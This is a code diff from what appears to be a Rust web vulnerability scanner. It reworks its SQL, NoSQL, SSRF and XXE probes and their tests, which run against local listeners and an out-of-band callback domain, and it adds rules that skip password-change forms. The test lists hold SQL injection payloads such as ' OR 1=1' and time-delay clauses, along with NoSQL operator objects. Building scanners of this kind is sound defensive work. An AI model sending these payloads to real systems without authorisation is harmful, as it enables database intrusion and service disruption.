+        let host = format!("abcdefghij0123456789{}.oast.example", pending.marker);
+        let calls = Calls::default();
+        calls.lock().unwrap().push((0, "dns", host.clone()));
+        if fetched {
+            calls.lock().unwrap().push((1, "http", host));
+        }
+        let (_, listening) = registered(calls).await;
+        let pending = [pending];
+        let callbacks = heard(listening, &pending).await;
+        pending[0].proven(&callbacks).cloned().unwrap_or_default()
+    }
+
+    async fn ssrf_pending() -> PendingOob {
+        let (oc, listening) = registered(Calls::default()).await;
+        let mut site = site_of(false, |_, _| r(200, "saved"));
+        site.param = "callback_url".into();
+        let q = OobQueue::default();
+        let none = std::sync::Mutex::default();
+        let direct = direct();
+        let now = probe_ssrf(
+            &direct,
+            None,
+            &site,
+            Some(&oc),
+            Some(&listening.reg),
+            Some(&q),
+            &[],
+            &none,
+        )
+        .await;
+        assert_eq!(now, None);
+        q.into_inner()
+            .unwrap()
+            .pop()
+            .expect("one payload is parked")
+    }
+
+    async fn xxe_pending() -> PendingOob {
+        let (oc, listening) = registered(Calls::default()).await;
+        let site = site_of(false, |_, _| r(200, "<?xml version=\"1.0\"?><ok/>"));
+        let q = OobQueue::default();
+        let seen = SeenSet::default();
+        let direct = direct();
+        let now = crate::xml::probe(
+            &direct,
+            "POST",
+            &site.url,
+            Some(&oc),
+            Some(&listening.reg),
+            Some(&q),
+            &seen,
+        )
+        .await;
+        assert_eq!(now, [] as [Value; 0]);
+        q.into_inner()
+            .unwrap()
+            .pop()
+            .expect("one payload is parked")
+    }
+
+    /// A name that was looked up is reported as that, and as a fetch only when a request
+    /// came, which it does after its own lookup.
+    #[tokio::test]
+    async fn a_lookup_is_not_reported_as_a_fetch() {
+        for (class, looked_up, fetched) in [
+            (
+                "ssrf",
+                proven_by(ssrf_pending().await, false).await,
+                proven_by(ssrf_pending().await, true).await,
+            ),
+            (
+                "xxe",
+                proven_by(xxe_pending().await, false).await,
+                proven_by(xxe_pending().await, true).await,
+            ),
+        ] {
+            assert_eq!(looked_up["vuln_class"], class);
+            assert_eq!(looked_up["confidence"], "tentative", "{looked_up}");
+            assert_ne!(looked_up["severity"], "high", "{looked_up}");
+            let said = looked_up["description"].as_str().unwrap_or_default();
+            assert!(said.contains("was looked up"), "{said}");
+
+            assert_eq!(fetched["vuln_class"], class);
+            assert_eq!(fetched["confidence"], "confirmed", "{fetched}");
+            assert_eq!(fetched["severity"], "high", "{fetched}");
+        }
+    }
+
+    /// Of two payloads for one bug, the one that was fetched is reported and not the one
+    /// that was only looked up, whichever was sent first.
+    #[tokio::test]
+    async fn a_lookup_does_not_stand_in_for_the_fetch_of_the_same_bug() {
+        for fetched in [0, 1] {
+            let pending = vec![ssrf_pending().await, ssrf_pending().await];
+            let callbacks = pending
+                .iter()
+                .enumerate()
+                .map(|(i, p)| Callback {
+                    host: format!("{}.oast.example", p.marker),
+                    requested: i == fetched,
+                })
+                .collect();
+            let (tx, mut rx) = mpsc::unbounded_channel();
+            let found = report_proven(pending, &callbacks, &SeenSet::default(), &tx);
+            assert_eq!(found, 1);
+            let sent = rx.try_recv().expect("the finding is sent");
+            assert_eq!(sent["data"]["confidence"], "confirmed", "{sent}");
+            assert_eq!(sent["data"]["severity"], "high", "{sent}");
+            assert!(rx.try_recv().is_err(), "one bug is reported once");
+        }
+    }
+}
+
+/// The names in the query of `url`, decoded.
+pub(crate) fn query_param_names(url: &str) -> Vec<String> {
     let q = match url.split_once('?') {
         Some((_, q)) => q.split('#').next().unwrap_or(q),
         None => return Vec::new(),
@@ -5119,23 +6091,80 @@ fn query_param_names(url: &str) -> Vec<String> {
     let mut out = Vec::new();
     for pair in q.split('&').filter(|s| !s.is_empty()) {
         let k = pair.split_once('=').map(|(k, _)| k).unwrap_or(pair);
-        if !k.is_empty() && !out.contains(&k.to_string()) {
-            out.push(k.to_string());
+        let k = pct_decode(k);
+        if !k.is_empty() && !out.contains(&k) {
+            out.push(k);
         }
     }
     out
 }
 
-fn current_value(url: &str, param: &str) -> Option<String> {
+/// `params`, the names handed in for the query of `url`, decoded and each once. A capture hands
+/// in a name as it stands in the URL, `filter%5Bstatus%5D`, and a crawl both that and the name
+/// it is read as.
+fn decoded_names(url: &str, params: &[String]) -> Vec<String> {
+    let in_url = query_param_names(url);
+    let mut out = Vec::new();
+    for name in params {
+        let name = match in_url.contains(name) {
+            true => name.clone(),
+            false => pct_decode(name),
+        };
+        if !out.contains(&name) {
+            out.push(name);
+        }
+    }
+    out
+}
+
+/// The fields of a form under the names the application reads. One handed in under two spellings,
+/// `user%5Bemail%5D` and `user[email]`, is one field, with the value and the type of either. A
+/// name repeated in one spelling stays repeated, as `tag[]` may be.
+fn decoded_fields(body: Vec<BodyField>) -> Vec<BodyField> {
+    let mut out: Vec<(String, BodyField)> = Vec::new();
+    for mut f in body {
+        let name = decoded_field_name(&f.name);
+        let spelling = std::mem::replace(&mut f.name, name);
+        let same = |(as_sent, kept): &&mut (String, BodyField)| {
+            kept.name == f.name && *as_sent != spelling
+        };
+        if let Some((_, kept)) = out.iter_mut().find(same) {
+            if kept.value.is_empty() {
+                kept.value = f.value;
+            }
+            kept.ty = kept.ty.take().or(f.ty);
+        } else {
+            out.push((spelling, f));
+        }
+    }
+    out.into_iter().map(|(_, f)| f).collect()
+}
+
+/// The name of a form field, decoded where it has a character written as a percent sign and two
+/// hex digits.
+pub(crate) fn decoded_field_name(name: &str) -> String {
+    let hex = |b: u8| b.is_ascii_hexdigit();
+    let encoded = name
+        .as_bytes()
+        .windows(3)
+        .any(|w| w[0] == b'%' && hex(w[1]) && hex(w[2]));
+    if encoded {
+        pct_decode(name)
+    } else {
+        name.to_string()
+    }
+}
+
+pub(crate) fn current_value(url: &str, param: &str) -> Option<String> {
     let q = url
         .split_once('?')
         .map(|(_, q)| q.split('#').next().unwrap_or(q))?;
     for pair in q.split('&') {
         if let Some((k, v)) = pair.split_once('=') {
-            if k == param {
+            if pct_decode(k) == param {
                 return Some(pct_decode(v));
             }
-        } else if pair == param {
+        } else if pct_decode(pair) == param {
             return Some(String::new());
         }
     }
@@ -5156,15 +6185,15 @@ fn set_param(url: &str, param: &str, value: &str) -> String {
     let mut replaced = false;
     for pair in query.split('&').filter(|s| !s.is_empty()) {
         let k = pair.split_once('=').map(|(k, _)| k).unwrap_or(pair);
-        if k == param {
-            parts.push(format!("{param}={enc}"));
+        if pct_decode(k) == param {
+            parts.push(format!("{k}={enc}"));
             replaced = true;
         } else {
             parts.push(pair.to_string());
         }
     }
     if !replaced {
-        parts.push(format!("{param}={enc}"));
+        parts.push(format!("{}={enc}", pct_encode(param)));
     }
     let mut out = format!("{path}?{}", parts.join("&"));
     if let Some(f) = frag {
@@ -5294,7 +6323,7 @@ mod scope_tests {
 mod boolean_oracle_tests {
     use super::*;
 
-    fn r(status: u16, body: &str) -> Resp {
+    pub(super) fn r(status: u16, body: &str) -> Resp {
         Resp {
             status,
             body: body.to_string(),
@@ -5310,7 +6339,10 @@ mod boolean_oracle_tests {
         let base = r(200, "{ \"isCarPresent\": true}");
         let t = r(200, "{ \"isCarPresent\": true}");
         let f = r(200, "{ \"isCarPresent\": false}");
-        assert!(boolean_differential(&base, &t, &f, 24));
+        assert_eq!(
+            boolean_differential(&Normal::of(&base, 24), &t, &f),
+            Some(Tracks::True)
+        );
     }
 
     /// The three ways a non-injectable endpoint differs, all excluded.
@@ -5320,7 +6352,7 @@ mod boolean_oracle_tests {
         let base = r(200, "you searched for: 1");
         let t = r(200, "you searched for: 1 AND 1=1");
         let f = r(200, "you searched for: 1 AND 1=2");
-        assert!(!boolean_differential(&base, &t, &f, 24));
+        assert_eq!(boolean_differential(&Normal::of(&base, 24), &t, &f), None);
     }
 
     #[test]
@@ -5328,7 +6360,7 @@ mod boolean_oracle_tests {
         let base = r(200, "{ \"isCarPresent\": true}");
         let t = r(200, "{ \"isCarPresent\": true}");
         let f = r(200, "{ \"isCarPresent\": true}");
-        assert!(!boolean_differential(&base, &t, &f, 24));
+        assert_eq!(boolean_differential(&Normal::of(&base, 24), &t, &f), None);
     }
 
     #[test]
@@ -5336,7 +6368,7 @@ mod boolean_oracle_tests {
         let base = r(200, "{ \"isCarPresent\": true}");
         let t = r(200, "{ \"error\": \"id must be numeric\"}");
         let f = r(200, "{ \"error\": \"id must be numeric\"}");
-        assert!(!boolean_differential(&base, &t, &f, 24));
+        assert_eq!(boolean_differential(&Normal::of(&base, 24), &t, &f), None);
     }
 
     /// A filter that blocks one clause and allows the other changes the status,
@@ -5346,7 +6378,7 @@ mod boolean_oracle_tests {
         let base = r(200, "{ \"isCarPresent\": true}");
         let t = r(200, "{ \"isCarPresent\": true}");
         let f = r(403, "blocked");
-        assert!(!boolean_differential(&base, &t, &f, 24));
+        assert_eq!(boolean_differential(&Normal::of(&base, 24), &t, &f), None);
     }
 
     /// The length path still works where it always did, and still refuses a
@@ -5356,12 +6388,239 @@ mod boolean_oracle_tests {
         let base = r(200, &"x".repeat(900));
         let t = r(200, &"x".repeat(900));
         let f = r(200, &"x".repeat(200));
-        assert!(boolean_differential(&base, &t, &f, 24));
+        assert_eq!(
+            boolean_differential(&Normal::of(&base, 24), &t, &f),
+            Some(Tracks::True)
+        );
 
         let b2 = r(200, &"x".repeat(900));
         let t2 = r(200, &format!("{}y", "x".repeat(895)));
         let f2 = r(200, &format!("{}z", "x".repeat(896)));
-        assert!(!boolean_differential(&b2, &t2, &f2, 24));
+        assert_eq!(boolean_differential(&Normal::of(&b2, 24), &t2, &f2), None);
+    }
+
+    /// The same on a page long enough for the length path: a refusal of the true condition
+    /// is a filter. A false one refused is what a missing row can look like, and so is a
+    /// sign-in that is refused until the condition holds.
+    #[test]
+    fn a_refused_true_condition_is_not_an_oracle_by_its_length() {
+        let page = r(200, &"x".repeat(5000));
+        let blocked = r(403, &"x".repeat(300));
+        let normal = Normal::of(&page, 24);
+        assert_eq!(boolean_differential(&normal, &blocked, &page), None);
+        assert_eq!(
+            boolean_differential(&normal, &page, &blocked),
+            Some(Tracks::True)
+        );
+        assert_eq!(
+            boolean_differential(&Normal::of(&blocked, 24), &page, &blocked),
+            Some(Tracks::False)
+        );
+    }
+
+    /// Answers that vary by themselves raise the floor, and a body that matches the baseline
+    /// proves nothing when the next baseline does not.
+    #[test]
+    fn a_page_that_varies_by_itself_raises_the_floor() {
+        let (long, short) = (r(200, &"x".repeat(900)), r(200, &"x".repeat(700)));
+        let mut normal = Normal::of(&long, 24);
+        assert_eq!(normal.floor(), 24);
+        normal.add(&short);
+        assert_eq!(normal.floor(), 600);
+        assert_eq!(boolean_differential(&normal, &long, &short), None);
+    }
+
+    /// A site on a listener that answers each request with what `answer` makes of the value
+    /// it was sent, decoded, and of how many requests came before it. The value is a query
+    /// parameter, or the field of a JSON body.
+    pub(super) fn site_of(json: bool, answer: impl Fn(&str, u64) -> Resp + Send + 'static) -> Site {
+        use std::io::{Read, Write};
+        let l = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = l.local_addr().unwrap().port();
+        std::thread::spawn(move || {
+            for (n, s) in l.incoming().enumerate() {
+                let Ok(mut s) = s else { return };
+                let mut got = Vec::new();
+                let mut buf = [0u8; 4096];
+                let text = loop {
+                    let read = s.read(&mut buf).unwrap_or(0);
+                    got.extend_from_slice(&buf[..read]);
+                    let text = String::from_utf8_lossy(&got).into_owned();
+                    let whole = match text.split_once("\r\n\r\n") {
+                        Some((_, body)) => !json || body.ends_with('}'),
+                        None => false,
+                    };
+                    if whole || read == 0 {
+                        break text;
+                    }
+                };
+                let value = if json {
+                    let body = text.split_once("\r\n\r\n").map_or("", |(_, b)| b);
+                    let sent: Value = serde_json::from_str(body).unwrap_or_default();
+                    match sent["name"].as_str() {
+                        Some(text) => text.to_string(),
+                        None => sent["name"].to_string(),
+                    }
+                } else {
+                    let url = text.split(' ').nth(1).unwrap_or_default();
+                    crate::probe::pct_decode(url.split_once("id=").map_or("", |(_, v)| v))
+                };
+                let r = answer(&value, n as u64);
+                let _ = s.write_all(
+                    format!(
+                        "HTTP/1.1 {} X\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+                        r.status,
+                        r.body.len(),
+                        r.body
+                    )
+                    .as_bytes(),
+                );
+            }
+        });
+        let at = format!("http://127.0.0.1:{port}/item");
+        Site {
+            query: Vec::new(),
+            method: if json { "POST" } else { "GET" }.into(),
+            url: if json { at } else { format!("{at}?id=5") },
+            loc: if json { Loc::BodyJson } else { Loc::Query },
+            param: if json { "name" } else { "id" }.into(),
+            base_value: "5".into(),
+            body: vec![("name".into(), "5".into(), None)],
+            path_idx: 0,
+        }
+    }
+
+    async fn sqli_on(site: &Site) -> Option<Value> {
+        let client = transport::build_client(Default::default(), &transport::Egress::Direct)
+            .expect("a client");
+        let baseline = send_site(&client, site, "5").await.expect("a baseline");
+        probe_sqli(&client, site, &baseline, true).await
+    }
+
+    async fn nosqli_on(site: &Site) -> Option<Value> {
+        let client = transport::build_client(Default::default(), &transport::Egress::Direct)
+            .expect("a client");
+        let baseline = send_site(&client, site, "5").await.expect("a baseline");
+        probe_nosql(&client, site, &baseline).await
+    }
+
+    /// The reported case: a filter answers 403 to `1=1`, and the application ignores what
+    /// follows the 5. And two that no status gives away: the filter's page is a 200, or it
+    /// objects to `1=2`.
+    #[tokio::test]
+    async fn a_filter_that_reads_the_condition_is_not_sql() {
+        for (refused, status) in [("1=1", 403), ("1=1", 200), ("1=2", 403), ("1=2", 200)] {
+            let site = site_of(false, move |value, _| {
+                if value.contains(refused) {
+                    r(status, &"b".repeat(300))
+                } else {
+                    r(200, &"x".repeat(5000))
+                }
+            });
+            assert_eq!(sqli_on(&site).await, None, "{refused} answered {status}");
+        }
+    }
+
+    /// A query is still found: numeric, with the spaces filtered out, with a refusal for a
+    /// row that is not there, and quoted.
+    #[tokio::test]
+    async fn a_condition_that_is_evaluated_is_still_sql() {
+        // Whether the row for `5<rest>` is there, as a database would have it.
+        fn row(value: &str) -> bool {
+            let value = value.replace("/**/", " ").replace('\'', "");
+            let Some((_, condition)) = value.split_once(" AND ") else {
+                return value == "5";
+            };
+            let condition = condition.trim_end_matches("-- -");
+            let (not, comparison) = match condition.strip_prefix("NOT ") {
+                Some(rest) => (true, rest),
+                None => (false, condition),
+            };
+            comparison
+                .split_once('=')
+                .is_some_and(|(a, b)| (a == b) != not)
+        }
+        let page = |row: bool| "x".repeat(if row { 5000 } else { 300 });
+        let numeric = site_of(false, move |v, _| r(200, &page(row(v))));
+        let refused = site_of(false, move |v, _| {
+            r(if row(v) { 200 } else { 403 }, &page(row(v)))
+        });
+        let spaceless = site_of(false, move |v, _| r(200, &page(!v.contains(' ') && row(v))));
+        let one_word = site_of(false, move |v, _| {
+            r(200, if row(v) { "true" } else { "false" })
+        });
+        for (site, what) in [
+            (numeric, "numeric"),
+            (refused, "refused"),
+            (spaceless, "spaceless"),
+            (one_word, "one word"),
+        ] {
+            let found = sqli_on(&site).await.unwrap_or_default();
+            assert_eq!(found["vuln_class"], "sqli", "{what}");
+            let name = found["name"].as_str().unwrap_or_default();
+            assert!(name.contains("boolean"), "{what}: {name}");
+        }
+    }
+
+    /// An operator object that reaches a query is still found, and one that is only printed
+    /// back, four times over on a page as long as the usual one, is not.
+    #[tokio::test]
+    async fn an_operator_that_is_evaluated_is_nosql_injection() {
+        let page = |all: bool| "x".repeat(if all { 5000 } else { 300 });
+        let query = site_of(true, move |v, _| {
+            let sent: Value = serde_json::from_str(v).unwrap_or_default();
+            let (gt, lte) = (sent["$gt"].as_str(), sent["$lte"].as_str());
+            r(
+                200,
+                &page(gt == Some("") || lte.is_some_and(|v| !v.is_empty())),
+            )
+        });
+        let found = nosqli_on(&query).await.unwrap_or_default();
+        assert_eq!(found["vuln_class"], "nosqli");
+
+        let echo = site_of(true, |v, _| {
+            let object = v.starts_with('{');
+            r(200, &if object { v.repeat(4) } else { "x".repeat(76) })
+        });
+        assert_eq!(nosqli_on(&echo).await, None);
+    }
+
+    /// Pages whose size has nothing to do with what was sent: any size within a range, or
+    /// one of two.
+    #[tokio::test]
+    async fn a_page_of_changing_size_is_neither_sql_nor_nosql() {
+        // splitmix64, so each run of the test draws the same sizes.
+        fn draw(seed: u64, n: u64) -> u64 {
+            let mut z = (seed << 32 | n).wrapping_mul(0x9e37_79b9_7f4a_7c15);
+            z = (z ^ (z >> 30)).wrapping_mul(0xbf58_476d_1ce4_e5b9);
+            z = (z ^ (z >> 27)).wrapping_mul(0x94d0_49bb_1331_11eb);
+            z ^ (z >> 31)
+        }
+        let mut reported = Vec::new();
+        for seed in 0..200 {
+            let size = move |n: u64| {
+                let drawn = draw(seed, n);
+                let size = if seed % 2 == 0 {
+                    drawn % 3000
+                } else {
+                    drawn % 2 * 900
+                };
+                r(200, &"x".repeat(1000 + size as usize))
+            };
+            if nosqli_on(&site_of(true, move |_, n| size(n)))
+                .await
+                .is_some()
+            {
+                reported.push(("nosql", seed));
+            }
+            if sqli_on(&site_of(false, move |_, n| size(n)))
+                .await
+                .is_some()
+            {
+                reported.push(("sql", seed));
+            }
+        }
+        assert_eq!(reported, [], "of 200 pages each");
     }
 }
 
@@ -5456,6 +6715,23 @@ mod tests {
     use super::*;
 
     #[test]
+    fn a_query_on_a_url_without_a_path_is_in_neither_the_host_nor_the_path() {
+        for url in [
+            "https://a.example:8443?next=/login",
+            "a.example:8443#/login",
+        ] {
+            assert_eq!(
+                (host_of(url), path_only(url)),
+                ("a.example:8443".to_string(), String::new()),
+                "{url}"
+            );
+        }
+        let whole = "https://a.example/x/login?next=/y";
+        assert_eq!(host_of(whole), "a.example");
+        assert_eq!(path_only(whole), "/x/login");
+    }
+
+    #[test]
     fn json_body_keeps_baseline_fields_typed_and_fuzzes_as_string() {
         // name (string, fuzzed) + ownerId (integer) + enabled (boolean) + tags (array).
         let site = Site {
@@ -5530,13 +6806,19 @@ mod hint_tests {
                 "passwd".to_string(),
                 "Login".to_string(),
             ],
+            vec!["user".to_string(), "pwd".to_string()],
+            vec!["log".to_string(), "pass".to_string()],
+            // The same field in the query and in the body is one field.
+            vec!["pwd".to_string(), "pwd".to_string()],
+            vec!["client_secret".to_string(), "password".to_string()],
+            vec!["oauth2[client_secret]".to_string()],
             vec![
                 "email".to_string(),
                 "password".to_string(),
                 "remember".to_string(),
             ],
         ] {
-            assert_eq!(changes_a_credential(&names), None, "{names:?}");
+            assert!(!changes_a_credential(&names), "{names:?}");
         }
     }
 
@@ -5829,6 +7111,75 @@ mod hint_tests {
     }
 
     #[test]
+    fn a_payload_that_can_touch_other_rows_is_told_from_one_that_narrows() {
+        for p in [
+            " OR 1=1",
+            "' or '1'='1",
+            "/**/OR/**/1=1",
+            " AND 1=1-- -",
+            "' AND SLEEP(5)#",
+            ";WAITFOR DELAY '0:0:5'",
+            ";",
+        ] {
+            assert!(reaches_more_rows(p), "{p:?}");
+        }
+        for p in [
+            " AND 1=1",
+            "/**/AND/**/1=2",
+            "' AND '1'='1",
+            " AND SLEEP(5)",
+            "' cfx '",
+            "|",
+        ] {
+            assert!(!reaches_more_rows(p), "{p:?}");
+        }
+    }
+
+    #[test]
+    fn a_list_of_ids_is_told_from_one_value() {
+        let site = |param: &str, value: &str, ty: Option<&str>| Site {
+            method: "POST".into(),
+            url: "http://shop.test/remove".into(),
+            loc: Loc::BodyForm,
+            param: param.into(),
+            base_value: value.into(),
+            body: vec![(param.into(), value.into(), ty.map(String::from))],
+            query: Vec::new(),
+            path_idx: 0,
+        };
+        for (param, value, ty) in [
+            ("ids", "5", None),
+            ("itemIds", "5", None),
+            ("id[]", "5", None),
+            ("id[0]", "5", None),
+            ("remove", "5, 6", None),
+            ("remove", "", Some("array")),
+        ] {
+            assert!(site(param, value, ty).holds_a_list(), "{param}={value}");
+        }
+        for (param, value, ty) in [
+            ("id", "5", None),
+            ("user[name]", "5", None),
+            ("note", "one, and then another", None),
+            ("amount", ",", None),
+            ("id", "5", Some("integer")),
+        ] {
+            assert!(!site(param, value, ty).holds_a_list(), "{param}={value}");
+        }
+    }
+
+    #[test]
+    fn only_a_post_waits_for_writes_before_it_reaches_more_rows() {
+        for m in ["GET", "get", "HEAD", "OPTIONS", "QUERY", ""] {
+            assert!(may_reach_more_rows(m, false), "{m:?} reads");
+        }
+        for m in ["POST", "post", "DELETE", "MOVE"] {
+            assert!(!may_reach_more_rows(m, false), "{m:?} may write");
+            assert!(may_reach_more_rows(m, true), "{m:?} with writes enabled");
+        }
+    }
+
+    #[test]
     fn a_change_form_is_not_submitted() {
         // The exact endpoint that set DVWA's admin password to the crawl's own
         // sample value, and the shapes it appears in elsewhere.
@@ -5842,63 +7193,64 @@ mod hint_tests {
             vec!["password".to_string(), "password_confirmation".to_string()],
             vec!["password1".to_string(), "password2".to_string()],
             vec!["newPassword".to_string()],
+            // WordPress' profile form, and the short names other forms use.
+            vec![
+                "pass1".to_string(),
+                "pass1-text".to_string(),
+                "pass2".to_string(),
+                "email".to_string(),
+            ],
+            vec!["new_pwd".to_string(), "confirm_pwd".to_string()],
+            vec!["pwd1".to_string(), "pwd2".to_string()],
+            vec!["pw1".to_string(), "pw2".to_string()],
+            vec!["newPass".to_string()],
+            vec!["passphrase".to_string(), "passphrase_again".to_string()],
+            // Drupal's account form, and pairs that differ by a prefix or a number alone.
+            vec![
+                "mail".to_string(),
+                "pass[pass1]".to_string(),
+                "pass[pass2]".to_string(),
+            ],
+            vec!["user[pass2]".to_string()],
+            vec!["pass1".to_string(), "pass3".to_string()],
+            vec!["pwd".to_string(), "repwd".to_string()],
+            vec!["user[pass]".to_string(), "user[repass]".to_string()],
+            vec!["password".to_string(), "cpassword".to_string()],
+            vec!["password".to_string(), "re_password".to_string()],
+            vec!["userPw".to_string(), "userRpw".to_string()],
+            // Symfony's, and a second one that says password in another way.
+            vec![
+                "change_password_form[plainPassword][first]".to_string(),
+                "change_password_form[plainPassword][second]".to_string(),
+            ],
+            vec!["password".to_string(), "password_check".to_string()],
+            vec!["password".to_string(), "repass".to_string()],
+            vec!["password".to_string(), "cpass".to_string()],
+            vec!["old_password".to_string(), "password".to_string()],
+            vec!["password".to_string(), "currentPassword".to_string()],
         ];
         for names in cases {
-            assert!(changes_a_credential(&names).is_some(), "{names:?}");
+            assert!(changes_a_credential(&names), "{names:?}");
+        }
+    }
+
+    #[test]
+    fn a_sign_in_is_not_a_change_form() {
+        for names in [
+            vec!["username", "password", "client_secret"],
+            vec!["email", "current_password"],
+            vec!["login[password][first]", "username"],
+            vec!["password", "secret"],
+        ] {
+            let names: Vec<String> = names.into_iter().map(str::to_string).collect();
+            assert!(!changes_a_credential(&names), "{names:?}");
         }
     }
 
     #[test]
     fn an_endpoint_with_no_secret_is_never_skipped() {
         let names = vec!["id".to_string(), "Submit".to_string(), "page".to_string()];
-        assert_eq!(changes_a_credential(&names), None);
-    }
-
-    #[test]
-    fn the_control_keeps_the_length_and_loses_the_sql() {
-        for p in [
-            " AND 1=1",
-            " AND 1=2",
-            "' AND '1'='1",
-            "/**/AND/**/1=1",
-            " OR 1=1-- -",
-        ] {
-            let c = inert_like(p);
-            assert_eq!(c.len(), p.len(), "length must survive: {p:?} -> {c:?}");
-            for bad in ['\'', '"', '=', '-', '/', '*', '1', '2', ';'] {
-                assert!(!c.contains(bad), "{c:?} still carries {bad:?} from {p:?}");
-            }
-        }
-        // A true/false pair collapses to the same control, which is the point:
-        // two identical requests are the cleanest possible measure of whether the
-        // endpoint varies on its own.
-        assert_eq!(inert_like(" AND 1=1"), inert_like(" AND 1=2"));
-    }
-
-    #[test]
-    fn an_action_endpoint_is_not_requested() {
-        for u in [
-            "http://h/index.php?do=toggle-enforce-ssl&page=home.php",
-            "http://h/index.php?do=toggle-security&page=home.php",
-            "http://h/admin?action=delete&id=3",
-            "http://h/x?logout=1",
-        ] {
-            assert!(names_an_action(u).is_some(), "{u}");
-        }
-    }
-
-    #[test]
-    fn an_ordinary_endpoint_is_still_tested() {
-        for u in [
-            "http://h/index.php?page=user-info.php",
-            "http://h/hints-page-wrapper.php?level1HintIncludeFile=1",
-            "http://h/search?q=archives",
-            "http://h/api/locks?id=2",
-            "http://h/password/reset?token=abc",
-            "http://h/vulnerabilities/sqli/?id=1&Submit=Submit",
-        ] {
-            assert_eq!(names_an_action(u), None, "{u}");
-        }
+        assert!(!changes_a_credential(&names));
     }
 
     #[test]
@@ -5938,18 +7290,6 @@ mod hint_tests {
         // A submit control that repeats its own name is a button, not a person.
         assert!(!is_identity_field("Login", "Login"));
         assert!(!is_identity_field("login", "login"));
-    }
-
-    #[test]
-    fn a_verb_in_an_ordinary_value_is_still_tested() {
-        for u in [
-            "http://h/posts?category=archive",
-            "http://h/items?status=archive&sort=date",
-            "http://h/ui?tab=lock",
-            "http://h/index.php?page=2",
-        ] {
-            assert_eq!(names_an_action(u), None, "{u}");
-        }
     }
 
     #[test]
@@ -6009,10 +7349,27 @@ mod hint_tests {
             "passwd",
             "pwd",
             "client_secret",
+            "pass1-text",
+            "user[pass]",
+            "passConfirm",
+            "confirmpass",
+            "new_pw",
+            "cpw",
         ] {
             assert!(is_credential_field(n), "{n}");
         }
-        for n in ["user[id]", "username", "email", "token", "id", "Change"] {
+        for n in [
+            "user[id]",
+            "username",
+            "email",
+            "token",
+            "id",
+            "Change",
+            "passenger2",
+            "passport",
+            "compass",
+            "bypass_cache",
+        ] {
             assert!(!is_credential_field(n), "{n}");
         }
     }
@@ -6035,5 +7392,17 @@ mod hint_tests {
             "http://h/x"
         );
         assert_eq!(drop_param("http://h/x", "password"), "http://h/x");
+    }
+
+    /// A name is one parameter however it is written, and a percent sign or a plus that is
+    /// part of a name the URL has is not taken for an encoding.
+    #[test]
+    fn the_names_handed_in_are_those_the_url_has() {
+        let url = "http://h/x?a%5Bb%5D=1&c%2Bd=2&e%2525=3";
+        let given = ["a%5Bb%5D", "a[b]", "c+d", "c%2Bd", "e%25", "f+g"].map(String::from);
+        assert_eq!(
+            super::decoded_names(url, &given),
+            ["a[b]", "c+d", "e%25", "f g"]
+        );
     }
 }
